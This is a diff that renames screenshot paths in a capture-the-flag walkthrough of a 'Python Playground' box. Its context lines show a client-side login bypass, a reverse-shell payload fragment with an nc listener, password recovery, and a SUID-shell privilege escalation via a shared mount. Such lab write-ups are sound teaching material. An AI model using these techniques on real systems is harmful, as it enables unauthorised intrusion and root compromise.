@@ -37,17 +37,17 @@ nmap -sV -sC -p- -T5 <target-ip>
 
 Only two services are up — SSH on 22 and a Node.js/Express site on 80 claiming to be "Python Playground."
 
-![nmap results](assets/01-nmap.png)
+![nmap results](images/01-nmap.png)
 
 ### 2. Poking the website
 
 The landing page is just marketing copy and two links, **Login** and **Sign up**.
 
-![Landing page](assets/02-landing-page.png)
+![Landing page](images/02-landing-page.png)
 
 Both of those routes refuse to load — "due to some recent security issues, only admins can use the site right now." Dead end on the surface, so it's time to enumerate what isn't linked.
 
-![Login locked](assets/03-login-locked.png)
+![Login locked](images/03-login-locked.png)
 
 ### 3. Finding the hidden admin page
 
@@ -57,19 +57,19 @@ gobuster dir -u http://<target-ip> -w /usr/share/seclists/Discovery/Web-Content/
 
 That turns up `admin.html` — a page that exists but was never linked from the site itself.
 
-![gobuster finds admin.html](assets/04-gobuster.png)
+![gobuster finds admin.html](images/04-gobuster.png)
 
 ### 4. "Connor's Secret Admin Backdoor"
 
 `admin.html` is a login form for a user called Connor.
 
-![Admin login page](assets/05-admin-login.png)
+![Admin login page](images/05-admin-login.png)
 
 Reading the page source explains exactly why it's weak — a comment from the developer gives the game away before the code does:
 
 > "I suck at server side code, luckily I know how to make things secure without it - Connor"
 
-![Source comment from Connor](assets/06-source-comment.png)
+![Source comment from Connor](images/06-source-comment.png)
 
 The whole auth check runs **client-side**, in the browser. It compares a hash of the entered password against a hardcoded string:
 
@@ -103,7 +103,7 @@ document.forms[0].onsubmit = function (e) {
 };
 ```
 
-![Hash check in source](assets/07-source-hash-check.png)
+![Hash check in source](images/07-source-hash-check.png)
 
 Two things fall out of this immediately:
 - The "hidden" page it redirects to (`super-secret-admin-testing-panel.html`) is readable straight from the source — no need to pass the login at all.
@@ -113,7 +113,7 @@ Two things fall out of this immediately:
 
 Since the redirect target is just a static filename, browsing to `super-secret-admin-testing-panel.html` works without ever solving the password. It drops straight into a Python web console running server-side.
 
-![Python console](assets/08-python-console.png)
+![Python console](images/08-python-console.png)
 
 ### 6. Bypassing the "foolproof" blacklist
 
@@ -134,11 +134,11 @@ p.call(["/bin/sh", "-i"])
 
 With a listener running (`nc -lvnp 4444`) and that pasted into the console, the shell lands as **root** inside the app's container:
 
-![Reverse shell as root](assets/09-reverse-shell.png)
+![Reverse shell as root](images/09-reverse-shell.png)
 
 `flag1.txt` sits in root's home:
 
-![Flag 1 recovered](assets/10-flag1.png)
+![Flag 1 recovered](images/10-flag1.png)
 
 ### 7. Reversing Connor's password
 
@@ -169,7 +169,7 @@ print("Recovered Password:", password)
 
 Running it recovers Connor's plaintext password:
 
-![Password recovery script output](assets/11-password-recovery.png)
+![Password recovery script output](images/11-password-recovery.png)
 
 ### 8. SSH as Connor → flag 2
 
@@ -179,7 +179,7 @@ ssh connor@<target-ip>
 
 Logs in with the recovered password straight away. `flag2.txt` is sitting in Connor's home directory:
 
-![SSH login and flag 2](assets/12-ssh-flag2.png)
+![SSH login and flag 2](images/12-ssh-flag2.png)
 
 ### 9. Privesc via a shared log mount → flag 3
 
@@ -192,11 +192,11 @@ ls -l /mnt/log/sh
 # -rwsr-sr-x 1 root root 129816 ... /mnt/log/sh
 ```
 
-![Dropping a SUID shell into the shared mount](assets/13-mnt-log-setfuid.png)
+![Dropping a SUID shell into the shared mount](images/13-mnt-log-setfuid.png)
 
 Switching back to Connor's SSH session and running that same binary from its path on his side (`/var/log/sh -p`) pops a root shell, where `flag3.txt` is waiting in `/root`:
 
-![Root shell and flag 3](assets/14-root-flag3.png)
+![Root shell and flag 3](images/14-root-flag3.png)
 
 ## What I actually learned
 
